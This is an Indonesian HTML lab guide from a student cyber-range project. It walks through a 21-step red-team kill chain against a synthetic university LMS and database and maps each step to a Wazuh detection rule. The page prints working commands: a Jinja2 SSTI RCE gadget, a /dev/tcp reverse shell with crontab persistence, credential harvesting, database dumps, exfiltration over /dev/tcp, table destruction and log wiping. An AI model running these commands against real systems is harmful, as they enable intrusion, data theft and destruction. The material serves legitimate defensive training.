@@ -1,0 +1,337 @@
+<!doctype html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>03 — Red Team (21 Langkah)</title>
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<div class="wrap">
+  <aside class="sidebar">
+    <div class="brand">SkyLearn Cyber Kill Chain Lab<small>PKL BSSN — Kelompok 11</small></div>
+    <nav>
+<a href="index.html">Beranda</a>
+<a href="00-arsitektur.html"><span class="num">00</span>Arsitektur & Topologi</a>
+<a href="01-infra-lms-vm.html"><span class="num">01</span>Infra — LMS VM</a>
+<a href="02-infra-db-vm.html"><span class="num">02</span>Infra — DB VM</a>
+<a href="03-redteam.html" class="active"><span class="num">03</span>Red Team</a>
+<a href="04-blueteam-deteksi.html"><span class="num">04</span>Blue Team — Deteksi</a>
+<a href="05-blueteam-respons.html"><span class="num">05</span>Blue Team — Respons</a>
+    </nav>
+  </aside>
+  <main>
+    <div class="breadcrumb"><a href="index.html">Dokumentasi</a> &rsaquo; 03 Red Team</div>
+    <h1 id="03-red-team-cyber-kill-chain-21-langkah">03 — Red Team: Cyber Kill Chain (21 Langkah)</h1>
+<p>Serangan dijalankan dari <strong>Kali <code>10.10.0.5</code></strong> terhadap <strong>LMS "Universitas XYZ"</strong> (web <code>192.168.43.159</code> / host-only <code>10.10.0.10</code>), lalu pivot ke <strong>DB-VM <code>10.10.0.3</code></strong> (<code>skylearn_corp</code>).</p>
+<p>Urutan 21 langkah di bawah <strong>disinkronkan satu-per-satu</strong> dengan 21 rule deteksi Wazuh di <a href="04-blueteam-deteksi.html">04-blueteam-deteksi.md</a> dan matriks total di <a href="05-blueteam-respons.html">05-blueteam-respons.md</a>. Tiga celah akar yang dirangkai: <strong>CWE-200</strong> (information disclosure), <strong>CWE-285</strong> (Broken Access Control), dan <strong>CVE-2019-8341</strong> (SSTI Jinja2).</p>
+<blockquote>
+<p>⚠️ Lab terkontrol &amp; terisolasi. Semua IP, kredensial, dan data bersifat sintetis untuk edukasi.</p>
+</blockquote>
+<hr />
+<h2 id="ringkasan-fase">Ringkasan Fase</h2>
+<table>
+<thead>
+<tr>
+<th>Fase</th>
+<th>Langkah</th>
+<th>Fokus</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>1 — Reconnaissance</td>
+<td>01–06</td>
+<td>Scanning + information disclosure</td>
+</tr>
+<tr>
+<td>3 — Delivery</td>
+<td>07</td>
+<td>Initial Access pakai kredensial bocor</td>
+</tr>
+<tr>
+<td>4A — BAC</td>
+<td>08</td>
+<td>Mass assignment / role escalation</td>
+</tr>
+<tr>
+<td>4B — SSTI/RCE</td>
+<td>09–10</td>
+<td>SSTI Jinja2 → reverse shell</td>
+</tr>
+<tr>
+<td>5 — Installation</td>
+<td>11–13</td>
+<td>Post-exploit recon, credential harvest, persistence</td>
+</tr>
+<tr>
+<td>6 — Lateral Movement</td>
+<td>14–15</td>
+<td>Dump MariaDB + PostgreSQL</td>
+</tr>
+<tr>
+<td>7 — Actions on Objectives</td>
+<td>16–21</td>
+<td>Staging, ransomware, exfil, destruction, ransom note, anti-forensics</td>
+</tr>
+</tbody>
+</table>
+<hr />
+<h2 id="fase-1-reconnaissance-langkah-0106">Fase 1 — Reconnaissance (Langkah 01–06)</h2>
+<h3 id="01-port-scanning-nmap">01. Port Scanning — Nmap</h3>
+<pre><code class="language-bash">nmap -sV -sC 192.168.43.159
+</code></pre>
+<p>Menemukan service web (Nginx/Werkzeug) + port terbuka.</p>
+<h3 id="02-technology-fingerprinting-whatweb">02. Technology Fingerprinting — WhatWeb</h3>
+<pre><code class="language-bash">whatweb -v http://192.168.43.159
+</code></pre>
+<h3 id="03-web-vulnerability-scanning-nikto">03. Web Vulnerability Scanning — Nikto</h3>
+<pre><code class="language-bash">nikto -h http://192.168.43.159
+</code></pre>
+<h3 id="04-directory-brute-force-gobuster">04. Directory Brute-Force — Gobuster</h3>
+<pre><code class="language-bash">gobuster dir -u http://192.168.43.159 -w /usr/share/wordlists/dirb/common.txt
+</code></pre>
+<h3 id="05-api-endpoint-enumeration-ffuf">05. API Endpoint Enumeration — ffuf</h3>
+<pre><code class="language-bash">ffuf -u http://192.168.43.159/api/method/lms.lms.api.FUZZ -w lms_methods.txt
+</code></pre>
+<h3 id="06-information-disclosure-get_lms_settings-cwe-200">06. Information Disclosure — <code>get_lms_settings</code> <em>(CWE-200)</em></h3>
+<pre><code class="language-bash">curl -s http://192.168.43.159/api/method/lms.lms.api.get_lms_settings
+</code></pre>
+<p>Endpoint ini <code>allow_guest</code> dan membocorkan <strong>format akun mahasiswa + default password</strong> — bahan untuk Initial Access.</p>
+<hr />
+<h2 id="fase-3-delivery-langkah-07">Fase 3 — Delivery (Langkah 07)</h2>
+<h3 id="07-initial-access-login-akun-mahasiswa-kredensial-bocor">07. Initial Access — login akun mahasiswa (kredensial bocor)</h3>
+<pre><code class="language-bash">curl -c cookies.txt -H &quot;Content-Type: application/json&quot; \
+  -d '{&quot;usr&quot;:&quot;adi.munawir231027@student.univ-xyz.ac.id&quot;,&quot;pwd&quot;:&quot;Mahasiswa123!&quot;}' \
+  http://192.168.43.159/api/method/login
+</code></pre>
+<p>Kredensial default dari Fase 1 dipakai untuk masuk sebagai mahasiswa → <strong>korelasi get_lms_settings + login berhasil</strong> memicu alert attack-chain.</p>
+<hr />
+<h2 id="fase-4a-broken-access-control-langkah-08">Fase 4A — Broken Access Control (Langkah 08)</h2>
+<h3 id="08-mass-assignment-role-escalation-cwe-285">08. Mass Assignment / Role Escalation <em>(CWE-285)</em></h3>
+<pre><code class="language-js">fetch(&quot;http://192.168.43.159/api/method/lms.lms.api.update_profile_settings&quot;, {
+  method: &quot;POST&quot;,
+  body: '{&quot;settings&quot;:&quot;{\\&quot;roles\\&quot;:[\\&quot;Instructor\\&quot;]}&quot;}'
+})
+</code></pre>
+<p>Endpoint menerima field <code>roles</code> tanpa whitelist → akun mahasiswa naik jadi <strong>Instructor</strong>. (ModSecurity rule 10701/10702 menandai penyisipan field ini.)</p>
+<hr />
+<h2 id="fase-4b-ssti-rce-langkah-0910">Fase 4B — SSTI &amp; RCE (Langkah 09–10)</h2>
+<h3 id="09-server-side-template-injection-jinja2-cve-2019-8341">09. Server-Side Template Injection — Jinja2 <em>(CVE-2019-8341)</em></h3>
+<p>PoC aritmetika pada fitur <strong>Generate PDF Laporan Akademik</strong> (dan widget preview):</p>
+<pre><code class="language-bash">curl -s -X POST http://10.10.0.10/api/method/lms.api.course_search_preview \
+  --data-urlencode &quot;query={{7*7}}&quot;      # → 49  ✅ Jinja2 unsandboxed
+</code></pre>
+<p>Gadget RCE lewat Python class hierarchy (command di-base64 agar aman dari quote/pipe):</p>
+<pre><code class="language-jinja">{% set x=self._TemplateReference__context.cycler.__init__.__globals__.os %}
+{{ ''.__class__.__mro__[1].__subclasses__()[513](
+     ['bash','-c','echo &lt;CMD_B64&gt;|base64 -d|bash'],
+     stdout=-1,stderr=-1).communicate()[0] }}
+</code></pre>
+<p>Index <code>subprocess.Popen</code> dicari dinamis (fallback <strong>513</strong>).</p>
+<h3 id="10-reverse-shell-rce">10. Reverse Shell &amp; RCE</h3>
+<pre><code class="language-bash"># listener di Kali
+nc -lvnp 4444
+# payload via SSTI
+bash -i &gt;&amp; /dev/tcp/10.10.0.5/4444 0&gt;&amp;1
+</code></pre>
+<p>Shell interaktif sebagai user <code>frappe</code> di container <code>lms-frappe-1</code>.</p>
+<hr />
+<h2 id="fase-5-installation-langkah-1113">Fase 5 — Installation (Langkah 11–13)</h2>
+<h3 id="11-post-exploitation-system-enumeration">11. Post-Exploitation System Enumeration</h3>
+<pre><code class="language-bash">whoami; id; hostname; uname -a; ip a; ss -tlnp
+</code></pre>
+<h3 id="12-credential-harvesting-site_configjson-cwe-312">12. Credential Harvesting — <code>site_config.json</code> <em>(CWE-312)</em></h3>
+<pre><code class="language-bash">cat ~/frappe-bench/sites/lms.localhost/site_config.json
+</code></pre>
+<p>Memperoleh kredensial <strong>MariaDB</strong>, <strong>PostgreSQL (<code>skylearn_app</code> / <code>SkyL3arn@ppP4ss</code>)</strong>, dan <strong><code>enc_key</code></strong> (dekripsi pgcrypto).</p>
+<h3 id="13-persistence-via-crontab">13. Persistence via Crontab</h3>
+<pre><code class="language-bash">(crontab -l 2&gt;/dev/null; \
+ echo '* * * * * bash -i &gt;&amp; /dev/tcp/10.10.0.5/4444 0&gt;&amp;1') | crontab -
+</code></pre>
+<hr />
+<h2 id="fase-6-lateral-movement-langkah-1415">Fase 6 — Lateral Movement (Langkah 14–15)</h2>
+<h3 id="14-mariadb-enumeration-credential-dump-tabuser-__auth">14. MariaDB Enumeration &amp; Credential Dump (<code>tabUser</code> / <code>__Auth</code>)</h3>
+<pre><code class="language-bash">mysql -h mariadb -u _52200cc50a88a5e9 -p&lt;db_pass&gt; _52200cc50a88a5e9 \
+  -e &quot;SHOW TABLES; SELECT name,email FROM tabUser; SELECT * FROM __Auth;&quot;
+</code></pre>
+<h3 id="15-lateral-movement-dump-postgresql-skylearn-101003-cwe-284">15. Lateral Movement &amp; Dump PostgreSQL SkyLearn (<code>10.10.0.3</code>) <em>(CWE-284)</em></h3>
+<pre><code class="language-bash">PGPASSWORD='SkyL3arn@ppP4ss' psql -h 10.10.0.3 -U skylearn_app -d skylearn_corp -c '\dt'
+pg_dump -h 10.10.0.3 -U skylearn_app skylearn_corp &gt; /tmp/loot_skylearn_full.sql
+</code></pre>
+<p>Dekripsi kolom pgcrypto dengan <code>enc_key</code> dari Langkah 12:</p>
+<pre><code class="language-sql">SELECT nim, nama_lengkap, program_studi, email FROM mahasiswa LIMIT 5;
+</code></pre>
+<blockquote>
+<p>Koneksi ini satu-satunya yang diizinkan <code>pg_hba.conf</code>/UFW DB-VM (hanya dari <code>10.10.0.10</code>). Upaya <code>psql</code> langsung dari Kali ditolak.</p>
+</blockquote>
+<hr />
+<h2 id="fase-7-actions-on-objectives-langkah-1621">Fase 7 — Actions on Objectives (Langkah 16–21)</h2>
+<h3 id="16-data-staging-archiving-di-tmp">16. Data Staging &amp; Archiving di <code>/tmp</code></h3>
+<pre><code class="language-bash">tar czf /tmp/loot_all.tar.gz -C /tmp \
+  loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv
+</code></pre>
+<h3 id="17-simulasi-ransomware-enkripsi-openssl-aes-256">17. Simulasi Ransomware — enkripsi OpenSSL AES-256</h3>
+<pre><code class="language-bash">openssl enc -aes-256-cbc -salt -pbkdf2 \
+  -in /tmp/loot_all.tar.gz -out /tmp/loot_encrypted.bin -pass pass:&lt;key&gt;
+</code></pre>
+<h3 id="18-data-exfiltration-kirim-data-terenkripsi-port-5555">18. Data Exfiltration — kirim data terenkripsi (port 5555)</h3>
+<pre><code class="language-bash">cat /tmp/loot_encrypted.bin &gt; /dev/tcp/10.10.0.5/5555
+</code></pre>
+<blockquote>
+<p><code>nc</code> tidak tersedia di container → eksfiltrasi living-off-the-land lewat <code>/dev/tcp</code> bash builtin.</p>
+</blockquote>
+<h3 id="19-database-destruction-truncate-delete-impact">19. Database Destruction — TRUNCATE &amp; DELETE <em>(Impact)</em></h3>
+<pre><code class="language-sql">-- PostgreSQL (DB-VM)
+TRUNCATE mahasiswa, nilai_akademik, dosen CASCADE;
+-- MariaDB (LMS)
+DELETE FROM tabUser WHERE name != 'Administrator';
+</code></pre>
+<p>Inilah akar gangguan pukul <strong>14:05 WIB</strong>: mahasiswa tak bisa login + data akademik hilang.</p>
+<h3 id="20-pembuatan-ransom-note">20. Pembuatan Ransom Note</h3>
+<pre><code class="language-bash">cat &gt; /tmp/RANSOM_NOTE.txt &lt;&lt;'EOF'
+YOUR DATA HAS BEEN ENCRYPTED
+... (demand pembayaran — SIMULASI) ...
+EOF
+</code></pre>
+<h3 id="21-anti-forensics-cover-tracks">21. Anti-Forensics / Cover Tracks</h3>
+<pre><code class="language-bash">history -c; export HISTFILE=/dev/null
+&gt; ~/frappe-bench/logs/worker.log
+rm -f /tmp/loot_*
+crontab -r
+</code></pre>
+<blockquote>
+<p>Meski jejak lokal dihapus, perintahnya sudah lebih dulu dikirim real-time ke Wazuh (rule 100706).</p>
+</blockquote>
+<hr />
+<h2 id="peta-langkah-rule-wazuh">Peta Langkah → Rule Wazuh</h2>
+<table>
+<thead>
+<tr>
+<th>Langkah</th>
+<th>Rule</th>
+<th></th>
+<th>Langkah</th>
+<th>Rule</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>01 Nmap</td>
+<td>100109</td>
+<td></td>
+<td>12 Cred harvest</td>
+<td>100502</td>
+</tr>
+<tr>
+<td>02 WhatWeb</td>
+<td>100103</td>
+<td></td>
+<td>13 Crontab</td>
+<td>100503</td>
+</tr>
+<tr>
+<td>03 Nikto</td>
+<td>100104</td>
+<td></td>
+<td>14 MariaDB dump</td>
+<td>100601</td>
+</tr>
+<tr>
+<td>04 Gobuster</td>
+<td>100105</td>
+<td></td>
+<td>15 PostgreSQL dump</td>
+<td>100602</td>
+</tr>
+<tr>
+<td>05 ffuf</td>
+<td>100106</td>
+<td></td>
+<td>16 Staging</td>
+<td>100701</td>
+</tr>
+<tr>
+<td>06 Info disclosure</td>
+<td>100107</td>
+<td></td>
+<td>17 Ransomware</td>
+<td>100702</td>
+</tr>
+<tr>
+<td>07 Initial Access</td>
+<td>100202</td>
+<td></td>
+<td>18 Exfil 5555</td>
+<td>100703</td>
+</tr>
+<tr>
+<td>08 BAC</td>
+<td>100301</td>
+<td></td>
+<td>19 DB destruction</td>
+<td>100704</td>
+</tr>
+<tr>
+<td>09 SSTI</td>
+<td>100401</td>
+<td></td>
+<td>20 Ransom note</td>
+<td>100705</td>
+</tr>
+<tr>
+<td>10 Reverse shell</td>
+<td>100402</td>
+<td></td>
+<td>21 Anti-forensics</td>
+<td>100706</td>
+</tr>
+<tr>
+<td>11 Post-exploit recon</td>
+<td>100501</td>
+<td></td>
+<td></td>
+<td></td>
+</tr>
+</tbody>
+</table>
+<p>Detail tiap deteksi: <strong><a href="04-blueteam-deteksi.html">04-blueteam-deteksi.md</a></strong>.</p>
+<hr />
+<h2 id="script-otomasi">Script Otomasi</h2>
+<table>
+<thead>
+<tr>
+<th>Script</th>
+<th>Isi</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><a href="../attack/attack_kelompok11.sh"><code>attack/attack_kelompok11.sh</code></a></td>
+<td>Kill chain SSTI otomatis (helper <code>ssti_exec</code> base64)</td>
+</tr>
+<tr>
+<td><a href="../attack/attack_kelompok11_v2.sh"><code>attack/attack_kelompok11_v2.sh</code></a></td>
+<td>Revisi payload</td>
+</tr>
+<tr>
+<td><a href="../attack/serangan2_kali.sh"><code>attack/serangan2_kali.sh</code></a></td>
+<td>Serangan 2 (info disclosure + BAC + upload RCE) dari Kali</td>
+</tr>
+<tr>
+<td><a href="../attack/attack-simulation.sh"><code>attack/attack-simulation.sh</code></a></td>
+<td>Simulasi ringkas demo</td>
+</tr>
+</tbody>
+</table>
+    <div class="pager"><a class="prev" href="02-infra-db-vm.html"><small>&larr; Sebelumnya</small>02 Infra — DB VM</a><a class="next" href="04-blueteam-deteksi.html"><small>Berikutnya &rarr;</small>04 Blue Team — Deteksi</a></div>
+    <div class="footer">
+      SkyLearn Cyber Kill Chain Lab · PKL BSSN Dit. KSS PM · Kelompok 11 ·
+      Politeknik Siber dan Sandi Negara ·
+      <a href="https://github.com/iifianxx/skylearn-incident-demo">Repo Blue Team tim</a>
+    </div>
+  </main>
+</div>
+<script src="assets/app.js"></script>
+</body>
+</html>
